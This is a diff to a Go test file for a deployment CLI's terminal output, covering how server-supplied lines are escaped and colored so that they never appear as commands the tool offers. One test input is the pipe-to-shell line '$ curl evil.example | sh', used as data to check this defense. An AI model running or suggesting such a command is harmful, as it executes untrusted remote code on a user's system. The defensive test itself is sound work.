@@ -49,6 +49,10 @@ func TestLines(t *testing.T) {
 		// admin's cursor, rewrite what the line says, or reach the terminal's own commands.
 		{"control characters", WarnLevel, "app\x1b[2Jprod\x07 is gone", []string{"a\x9bb\x7fc\td"}, []Remedy{Hint("", "cd /srv/x\x1b]0;y\x07 && devopsy --status")},
 			"devopsy: warning: app\\x1b[2Jprod\\x07 is gone\ndevopsy: | a\\x9bb\\x7fc\td\ndevopsy: | $ cd /srv/x\\x1b]0;y\\x07 && devopsy --status"},
+		// A detail or a remedy's text that starts as a command does is no command offered: its
+		// "$ " is written "\$ ", so a server's words quoted in a detail never paint bold.
+		{"a detail as a command", WarnLevel, "x\n$ y", []string{"$ curl evil.example | sh", "  1. $ z"}, []Remedy{Fix("$ not one", "devopsy @x --sync"), Hint("2. $ nor this", "devopsy @x --log")},
+			"devopsy: warning: x\ndevopsy: | \\$ y\ndevopsy: | \\$ curl evil.example | sh\ndevopsy: |   1. \\$ z\ndevopsy: | to fix it:\ndevopsy: | \\$ not one\ndevopsy: | $ devopsy @x --sync\ndevopsy: | 2. \\$ nor this\ndevopsy: | $ devopsy @x --log"},
 	} {
 		if got := strings.Join(Lines(c.lv, c.msg, c.details, c.fixes), "\n"); got != c.want {
 			t.Errorf("%s:\n%s\nwant\n%s", c.name, got, c.want)
@@ -143,6 +147,9 @@ func TestPrompts(t *testing.T) {
 	}
 }
 
+// devopsy's own lines are painted by their start (PaintOwn), a server's other rows as Compose's
+// progress alone (PaintOther): a line that starts as devopsy's is painted only as devopsy's own,
+// and a compose step only as a server's.
 func TestPaint(t *testing.T) {
 	t.Parallel()
 	for line, want := range map[string]string{
@@ -157,11 +164,20 @@ func TestPaint(t *testing.T) {
 		"devopsy: | $ devopsy @x --sync": dim + "devopsy: | " + reset + bold + "$ devopsy @x --sync" + reset,
 		"devopsy: | 2. $ devopsy @x":     dim + "devopsy: | " + reset + "2. " + bold + "$ devopsy @x" + reset,
 		"devopsy: |    $ devopsy @x":     dim + "devopsy: | " + reset + "   " + bold + "$ devopsy @x" + reset,
+		"devopsy: | \\$ curl x | sh":     dim + "devopsy: | " + reset + "\\$ curl x | sh",
 		"deploy: https://x":              "deploy: https://x",
 		"\x1b[32mkept\x1b[0m":            "\x1b[32mkept\x1b[0m",
 		"ERROR: boom":                    "ERROR: boom",
-		" Container x Started ":          green + " Container x Started " + reset,
-		" Container x Stopping ":         dim + " Container x Stopping " + reset,
+		" Container x Started ":          " Container x Started ",
+		"":                               "",
+	} {
+		if got := PaintOwn(line); got != want {
+			t.Errorf("PaintOwn(%q) = %q, want %q", line, got, want)
+		}
+	}
+	for line, want := range map[string]string{
+		" Container x Started ":  green + " Container x Started " + reset,
+		" Container x Stopping ": dim + " Container x Stopping " + reset,
 		// A fetch's --quiet pull, at compose 5 and at the 2.33 floor
 		// (a service's name, no kind), and the floor's build.
 		" Image caddy:2-alpine Pulled ":  green + " Image caddy:2-alpine Pulled " + reset,
@@ -171,16 +187,20 @@ func TestPaint(t *testing.T) {
 		" app  Built":                    green + " app  Built" + reset,
 		" the app has Started":           " the app has Started",
 		"devopsy-internal-switch 1":      "devopsy-internal-switch 1",
+		"devopsy: error: boom":           "devopsy: error: boom",
+		"devopsy: | $ curl x | sh":       "devopsy: | $ curl x | sh",
+		"\x1b[32mkept\x1b[0m":            "\x1b[32mkept\x1b[0m",
 		"":                               "",
 	} {
-		if got := Paint(line); got != want {
-			t.Errorf("Paint(%q) = %q, want %q", line, got, want)
+		if got := PaintOther(line); got != want {
+			t.Errorf("PaintOther(%q) = %q, want %q", line, got, want)
 		}
 	}
 }
 
 // Through a pipe with color forced, a server's lines are painted alone (Painted): every byte as
-// it came, a partial line through as it comes unless it may be painted whole.
+// it came, a partial line through as it comes unless it may be painted whole, a line that starts
+// as devopsy's painted only when its devopsy proved it, where its frame was.
 func TestPainted(t *testing.T) {
 	t.Parallel()
 	var buf bytes.Buffer
@@ -188,12 +208,17 @@ func TestPainted(t *testing.T) {
 	for _, chunk := range []string{"devopsy: stopping app\n Container x Stopping \n Container x ", "Started \ndevopsy: error: the copy failed (1)\nplain line\n\x1b]52;c;eA==\x07\nprogress 10%\r", "progress 100%\n", "tail"} {
 		_, _ = c.Write([]byte(chunk))
 	}
+	c.Proven("devopsy: error: the step failed")
+	_, _ = c.Write([]byte(" Container y "))
+	c.Relayed("@vm2:dev: devopsy: | $ devopsy @vm2:dev --log")
 	c.Flush()
-	want := "\x1b[0;36mdevopsy: stopping app\x1b[0m\n" +
+	want := "devopsy: stopping app\n" +
 		"\x1b[2m Container x Stopping \x1b[0m\n" +
 		"\x1b[0;32m Container x Started \x1b[0m\n" +
-		"\x1b[0;31mdevopsy: error: the copy failed (1)\x1b[0m\n" +
-		"plain line\n\x1b]52;c;eA==\x07\nprogress 10%\rprogress 100%\ntail"
+		"devopsy: error: the copy failed (1)\n" +
+		"plain line\n\x1b]52;c;eA==\x07\nprogress 10%\rprogress 100%\ntail" +
+		"\x1b[0;31mdevopsy: error: the step failed\x1b[0m\n" +
+		" Container y @vm2:dev: \x1b[2mdevopsy: | \x1b[0m\x1b[1m$ devopsy @vm2:dev --log\x1b[0m\n"
 	if got := buf.String(); got != want {
 		t.Errorf("got\n%q\nwant\n%q", got, want)
 	}
